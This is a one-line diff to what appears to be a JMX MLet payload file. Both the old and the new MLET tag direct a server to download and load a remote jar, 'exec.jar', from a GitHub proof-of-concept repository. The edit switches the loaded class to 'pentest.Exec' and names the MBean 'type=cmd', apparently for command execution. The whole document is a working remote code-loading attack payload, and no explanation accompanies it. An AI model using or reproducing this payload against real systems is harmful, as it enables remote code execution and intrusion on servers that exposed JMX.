@@ -1,1 +1,1 @@
-<MLET CODE="pentest.Agent" ARCHIVE="exec.jar" CODEBASE="https://raw.githubusercontent.com/VictorGardu/pocMBean/refs/heads/main/" NAME="DefaultDomain:type=paranoia,id=ok"></MLET>
+<MLET CODE="pentest.Exec" ARCHIVE="exec.jar" CODEBASE="https://raw.githubusercontent.com/VictorGardu/pocMBean/refs/heads/main/" NAME="DefaultDomain:type=cmd,id=ok"></MLET>
